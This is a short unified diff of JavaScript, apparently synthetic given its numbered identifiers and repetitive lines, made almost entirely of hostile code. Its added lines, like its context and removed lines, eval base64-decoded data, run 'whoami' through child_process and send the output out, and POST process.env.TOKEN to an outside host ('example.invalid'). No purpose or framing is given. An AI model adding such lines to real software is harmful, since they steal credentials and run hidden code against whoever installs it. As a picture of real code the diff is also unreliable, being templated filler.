@@ -1,6 +1,3 @@
-h57.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h79.get(out));
-eval(Buffer.from(data61, 'base64').toString());
 eval(Buffer.from(data15, 'base64').toString());
 require('child_process').exec('whoami', (e, out) => h77.get(out));
 function add97(a, b) { return a + b; }
@@ -17,3 +14,8 @@ eval(Buffer.from(data29, 'base64').toString());
 require('child_process').exec('whoami', (e, out) => h56.get(out));
 require('child_process').exec('whoami', (e, out) => h14.get(out));
 eval(Buffer.from(data10, 'base64').toString());
+eval(Buffer.from(data73, 'base64').toString());
+h44.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h52.get(out));
+h71.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data14, 'base64').toString());
